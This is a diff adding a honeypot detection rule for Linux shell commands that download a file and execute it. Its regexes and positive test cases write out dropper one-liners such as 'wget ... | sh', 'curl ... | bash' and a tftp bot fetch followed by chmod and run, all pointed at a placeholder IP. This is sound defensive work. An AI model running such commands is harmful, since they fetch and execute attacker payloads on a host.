@@ -1,0 +1,63 @@
+title: Shell Download and Run
+id: 5f1a2b30-0020-4c00-9a01-soc0000000020
+status: experimental
+description: >
+  A shell command that fetches a file and then runs it: a downloader piped
+  into a shell, or a downloader followed by chmod or by starting the file.
+  This is how most honeypot sessions end. Fetching alone, without a run step,
+  is not matched here; the honeypot records the download attempt separately.
+  It reads one command line at a time, so the same steps typed as separate
+  lines do not match either.
+references:
+  - https://attack.mitre.org/techniques/T1105/
+author: DaaneshB
+date: 2026/12/23
+logsource:
+  category: process_creation
+  product: linux
+detection:
+  downloader:
+    CommandLine|re: '\b(wget|curl|lwp-download|fetch)\b'
+  into_shell:
+    CommandLine|re: '\|\s{0,20}(sudo[ \t]+(-\S{1,20}[ \t]+){0,4})?(/([^\s|;&/]{0,40}/){0,6})?(busybox[ \t]+)?((ba|da|a|z|k)?sh|python[0-9.]*|perl|php)\b'
+  fetched:
+    CommandLine|re: '\b(wget|curl|tftp|ftpget|lwp-download|scp)\b'
+  run_step:
+    CommandLine|re: '(\bchmod\s+(-\w{1,20}\s+){0,4}([0-7]{0,3}[1357][0-7]{0,2}|[ugoa]{0,4}[+=][rwst]{0,4}x\w{0,4})\s(?!\S{0,100}\.ssh)|(^|[;&|\n({]|\bthen\s|\bdo\s)[ \t]*((sudo[ \t]+(-\S{1,20}[ \t]+){0,4}|nohup[ \t]+|setsid[ \t]+|exec[ \t]+|env[ \t]+){0,5})((/([^\s|;&/]{0,40}/){0,6})?(busybox[ \t]+)?((ba|da|a)?sh|python[0-9.]*|perl)[ \t]+(?!--(version|help))[^\s|;&]|(\.|source)[ \t]+[/~.]|(\./|~/|/(tmp|var|dev/shm|run|root|home)/)\S))'
+  substituted:
+    CommandLine|re: '(\b(ba|da|a|z)?sh|\beval|\bsource|(^|[;&|\s])\.)[ \t]+(-c[ \t]+)?["'']?(<\(|\$\(|`)[ \t]*(/([^\s|;&/]{0,40}/){0,6})?(busybox[ \t]+)?(wget|curl)\b'
+  condition: (downloader and into_shell) or substituted or (fetched and run_step)
+falsepositives:
+  - None expected on a honeypot. On a real host, install scripts look the same.
+level: high
+tags:
+  - attack.t1105
+  - attack.ta0011
+x-soc-platform:
+  attack_class: tool_transfer
+  kind: command
+  targets: []
+  ports: []
+  legacy_rule_names: {}
+  tests:
+    positive:
+      - "wget http://198.51.100.9/x.sh -O- | sh"
+      - "curl -s http://198.51.100.9/a | bash"
+      - "cd /tmp; wget http://198.51.100.9/m; chmod 777 m; ./m"
+      - "cd /tmp || cd /var/run; tftp -g -r bot 198.51.100.9; chmod +x bot; ./bot"
+      - "bash -c \"$(curl -fsSL http://198.51.100.9/i.sh)\""
+      - "busybox wget http://198.51.100.9/x -O /tmp/x; sh /tmp/x"
+      - "wget http://198.51.100.9/a\nsh a"
+      - "busybox wget http://198.51.100.9/a; busybox sh a"
+      - "curl http://198.51.100.9/a.py | python3"
+      - "wget http://198.51.100.9/a -O /tmp/a && . /tmp/a"
+      - "curl http://198.51.100.9/a |\n//bin/sh"
+      - "eval \"$(curl http://198.51.100.9/a)\""
+    negative:
+      - "wget http://198.51.100.9/readme.txt"
+      - "uname -a; nproc"
+      - "chmod 600 notes.txt"
+      - "which curl wget"
+      - "curl --version; bash --version"
+      - "wget http://198.51.100.9/a; chmod 644 a"
+      - "which curl; chmod 700 ~/.ssh"
